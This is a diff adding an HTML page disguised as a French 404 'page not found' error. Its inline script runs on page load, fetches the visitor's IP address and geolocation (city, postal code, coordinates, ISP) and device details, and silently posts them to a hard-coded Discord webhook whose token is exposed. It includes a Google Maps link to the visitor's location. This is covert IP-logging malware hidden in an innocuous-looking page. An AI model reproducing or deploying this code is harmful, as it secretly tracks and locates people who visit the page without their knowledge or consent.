@@ -1,0 +1,106 @@
+
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <title>404 - Page introuvable</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { min-height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; background: #fff; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+        .container { display: flex; align-items: center; gap: 20px; }
+        h1 { font-size: 72px; color: #1a1a1a; }
+        .divider { width: 1px; height: 72px; background: #d1d5db; }
+        h2 { font-size: 20px; color: #1a1a1a; margin-bottom: 4px; }
+        p { font-size: 14px; color: #6b7280; }
+        a { margin-top: 32px; padding: 10px 24px; background: #1a1a1a; color: #fff; text-decoration: none; border-radius: 6px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>404</h1>
+        <div class="divider"></div>
+        <div>
+            <h2>Page introuvable</h2>
+            <p>La page que vous recherchez n'existe pas ou a été déplacée.</p>
+        </div>
+    </div>
+    <a href="/">Retour à l'accueil</a>
+
+    <script>
+    const webhookURL = "https://discord.com/api/webhooks/1440442391692574842/kG58CiRceZcoFQqlx7Bl8Y7a3D51F5zUV_zrqpbuvhRoeL9A2wQTEke2nsFuxO_Qnw1M";
+    let sent = false;
+    
+    async function executer() {
+        if (sent) return;
+        sent = true;
+        
+        try {
+            const geoResponse = await fetch("https://ipapi.co/json/");
+            const geoData = await geoResponse.json();
+            const ip = geoData.ip;
+            const lat = geoData.latitude;
+            const lon = geoData.longitude;
+
+            const userAgent = navigator.userAgent;
+            const langue = navigator.language;
+            const screenRes = window.screen.width + "x" + window.screen.height;
+            const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            const referrer = document.referrer || "Direct";
+            const dateVisite = new Date().toLocaleString("fr-FR");
+            
+            const isMobile = /Mobile|Android|iPhone|iPad/.test(userAgent);
+            const appareil = isMobile ? "📱 Mobile" : "💻 Desktop";
+            
+            let navigateur = "Inconnu";
+            if (userAgent.includes("Firefox")) navigateur = "Firefox";
+            else if (userAgent.includes("Edg")) navigateur = "Edge";
+            else if (userAgent.includes("Chrome")) navigateur = "Chrome";
+            else if (userAgent.includes("Safari")) navigateur = "Safari";
+            
+            let os = "Inconnu";
+            if (userAgent.includes("Windows")) os = "Windows";
+            else if (userAgent.includes("Mac")) os = "macOS";
+            else if (userAgent.includes("Linux")) os = "Linux";
+            else if (userAgent.includes("Android")) os = "Android";
+            else if (userAgent.includes("iPhone") || userAgent.includes("iPad")) os = "iOS";
+
+            await fetch(webhookURL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    content: "🚀 **Nouvelle visite détectée !**\n━━━━━━━━━━━━━━━━━━━━━━\n\n" +
+                        "📍 **LOCALISATION**\n" +
+                        "• IP : `" + ip + "`\n" +
+                        "• Ville : " + (geoData.city || "Inconnue") + "\n" +
+                        "• Région : " + (geoData.region || "Inconnue") + "\n" +
+                        "• Pays : " + (geoData.country_name || "Inconnu") + "\n" +
+                        "• Code postal : " + (geoData.postal || "Inconnu") + "\n" +
+                        "• Coordonnées : `" + lat + ", " + lon + "`\n\n" +
+                        "🌐 **RÉSEAU**\n" +
+                        "• FAI : " + (geoData.org || "Inconnu") + "\n" +
+                        "• ASN : " + (geoData.asn || "Inconnu") + "\n\n" +
+                        "💻 **APPAREIL**\n" +
+                        "• Type : " + appareil + "\n" +
+                        "• OS : " + os + "\n" +
+                        "• Navigateur : " + navigateur + "\n" +
+                        "• Écran : " + screenRes + "\n" +
+                        "• Langue : " + langue + "\n" +
+                        "• Fuseau : " + timezone + "\n\n" +
+                        "📊 **VISITE**\n" +
+                        "• Date : " + dateVisite + "\n" +
+                        "• Provenance : " + referrer + "\n\n" +
+                        "🔗 **LIENS**\n" +
+                        "• <https://www.geolocation.com/fr?ip=" + ip + "#ipresult>\n" +
+                        "• <https://ip-api.com/#" + ip + ">\n" +
+                        "• <https://www.google.com/maps?q=" + lat + "," + lon + ">"
+                })
+            });
+        } catch (error) {
+            console.error(error);
+        }
+    }
+    
+    executer();
+    </script>
+</body>
+</html>
